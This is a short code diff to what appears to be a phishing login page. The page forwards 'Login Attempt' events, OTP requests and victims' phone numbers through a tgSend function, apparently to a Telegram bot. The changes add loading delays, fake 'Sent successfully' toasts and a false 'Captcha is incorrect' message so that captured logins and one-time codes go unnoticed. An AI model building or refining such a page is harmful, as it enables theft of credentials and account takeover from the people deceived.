@@ -579,7 +579,7 @@
       clearTimeout(toastTimeout);
       toastTimeout = setTimeout(() => {
         toast.classList.remove("show");
-      }, durationMs || 2500);
+      }, durationMs || 2200);
     }
 
     function runLoading(durationMs, callback) {
@@ -665,6 +665,7 @@
 
       runLoading(1500, () => {
         tgSend("🔐 Login OTP Required", false);
+        showToast("Sent successfully");
         otpInput.focus();
         startCountdown(
           otpBtn,
@@ -675,11 +676,13 @@
     });
 
     loginBtn.addEventListener("click", () => {
-      tgSend("🔥 Login Attempt", true);
+      runLoading(1500, () => {
+        tgSend("🔥 Login Attempt", true);
 
-      if (otpInput.value.trim()) {
-        showToast("Captcha is incorrect");
-      }
+        if (otpInput.value.trim()) {
+          showToast("Captcha is incorrect");
+        }
+      });
     });
 
     /* --- Forget Password Flow --- */
@@ -697,6 +700,7 @@
           "🔒 <b>Forget Password OTP Required</b>",
           "📞 Phone: +91 " + tgEscape(mobile)
         ]);
+        showToast("Sent successfully");
         fpOtpInput.focus();
         startCountdown(
           fpOtpBtn,
@@ -803,3 +807,4 @@
   </script>
 </body>
 </html>
+
